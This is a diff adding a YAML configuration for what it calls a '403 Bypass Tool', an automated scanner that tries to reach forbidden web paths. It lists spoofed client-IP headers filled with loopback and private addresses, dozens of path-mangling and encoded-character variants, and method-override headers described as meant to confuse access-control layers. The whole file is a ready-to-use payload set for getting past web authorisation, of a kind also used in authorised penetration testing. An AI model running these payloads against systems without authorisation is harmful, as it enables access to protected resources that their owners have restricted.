@@ -1,0 +1,152 @@
+# ─────────────────────────────────────────────
+#  403 Bypass Tool — Configuration
+# ─────────────────────────────────────────────
+
+# ── Concurrency ──────────────────────────────
+threads: 20          # parallel workers
+timeout: 10          # seconds per request
+delay: 0             # seconds between requests per thread (0 = no delay)
+
+# ── CDN filtering ────────────────────────────
+cdn_filter:
+  enabled: true      # drop IPs that belong to CDN ranges
+
+# ── IP sources for spoofing headers ──────────
+ip_sources:
+  resolve_from_input: true    # resolve all domains from url list
+  max_ips_per_domain: 1       # max resolved IPs per domain
+  max_total_ips: 20           # hard cap on total IP pool size
+  extra_ips:                  # always include these
+    - "127.0.0.1"
+    - "localhost"
+    - "0.0.0.0"
+    - "10.0.0.1"
+    - "192.168.1.1"
+    - "172.16.0.1"
+
+# ── Headers to inject ────────────────────────
+# Each entry will be tested separately (one header at a time per request).
+# Use {{IP}} as placeholder — replaced with each resolved/extra IP.
+headers:
+  - name: "X-Forwarded-For"
+    value: "{{IP}}"
+  - name: "X-Real-IP"
+    value: "{{IP}}"
+  - name: "X-Original-IP"
+    value: "{{IP}}"
+  - name: "X-Remote-IP"
+    value: "{{IP}}"
+  - name: "X-Client-IP"
+    value: "{{IP}}"
+  - name: "X-Custom-IP-Authorization"
+    value: "{{IP}}"
+  - name: "Forwarded"
+    value: "for={{IP}}"
+  - name: "X-Host"
+    value: "localhost"
+  - name: "X-Originating-IP"
+    value: "{{IP}}"
+  - name: "True-Client-IP"
+    value: "{{IP}}"
+
+# ── Path variants ────────────────────────────
+# {{PATH}} is replaced with the original path (e.g. /)
+path_variants:
+  - "{{PATH}}"          # baseline (still tested, to confirm 403)
+  - "{{PATH}}/"
+  - "/{{PATH}}"
+  - "{{PATH}}%20"
+  - "{{PATH}}%09"
+  - "{{PATH}}?"
+  - "{{PATH}}#"
+  - "{{PATH}}/*"
+  - "{{PATH}}.json"
+  - "{{PATH}}..;/"
+  - "{{PATH}}/."
+  - "//{{PATH}}"
+  - "/./{{PATH}}"
+  - "{{PATH}}%2f"
+  - "/{{PATH}}/%2f"
+  - "{{PATH}};/"
+  - "{{PATH}}~"
+  - "{{PATH}}?"
+  - "{{PATH}}/?"
+  - "{{PATH}}??"
+  - "{{PATH}}/?/"
+  - "{{PATH}}/??/"
+  - "{{PATH}}/.."
+  - "{{PATH}}/../"
+  - "{{PATH}}/./"
+  - "{{PATH}}/."
+  - "{{PATH}}/./"
+  - "{{PATH}}/.//"
+  - "/./{{PATH}}"
+  - "/./{{PATH}}/"
+  - "{{PATH}}%2f/"
+  - "{{PATH}}%20/"
+  - "{{PATH}}%09/"
+  - "{{PATH}}%0a"
+  - "{{PATH}}%0a/"
+  - "{{PATH}}%0d"
+  - "{{PATH}}%0d/"
+  - "{{PATH}}%25"
+  - "{{PATH}}%25/"
+  - "{{PATH}}%23"
+  - "{{PATH}}%23/"
+  - "{{PATH}}%26"
+  - "{{PATH}}%26/"
+  - "{{PATH}}%3f"
+  - "{{PATH}}%3f/"
+  - "{{PATH}}#/"
+  - "{{PATH}}#/./"
+  - "/..;/{{PATH}}"
+  - "/..;/{{PATH}}/"
+  - "/.;/{{PATH}}"
+  - "/.;/{{PATH}}/"
+  - "/;/{{PATH}}"
+  - "/;/{{PATH}}/"
+  - "//;//{{PATH}}"
+  - "//;//{{PATH}}/"
+  - "/%2e/{{PATH}}"
+  - "/%2e/{{PATH}}/"
+  - "/%20/{{PATH}}/%20"
+  - "/%20/{{PATH}}/%20/"
+  - "{{PATH}}/..;/"
+  - "{{PATH}}..;/"
+  - "{{PATH}};/"
+  - "{{PATH}}.css"
+  - "{{PATH}}.html"
+  - "{{PATH}}?id=1"
+  - '{{PATH}}/°/'
+  - "{{PATH}}/&"
+  - "{{PATH}}/-"
+  - "{{PATH}}/..%3B/"
+  - "{{PATH}}/;%2f..%2f..%2f"
+  - "/{{PATH^^}}"
+  - "/{{PATH^^}}/"
+  - '{{PATH}}/..\;/'
+  - "/*/{{PATH}}"
+  - "/*/{{PATH}}/"
+
+# ── HTTP Methods ─────────────────────────────
+methods:
+  - GET         # baseline
+  - POST
+  - HEAD
+
+# ── Method override headers ──────────────────
+# Sent alongside GET — tries to confuse ACL layer
+method_overrides:
+  enabled: true
+  headers:
+    - name: "X-HTTP-Method-Override"
+      value: "POST"
+    - name: "X-Method-Override"
+      value: "POST"
+
+# ── Output ───────────────────────────────────
+output:
+  format: "both"          # json | txt | both
+  file: "results"         # base name — results.json / results.txt created next to script
+  only_bypassed: true     # if false — log all responses including still-403
+  show_progress: true
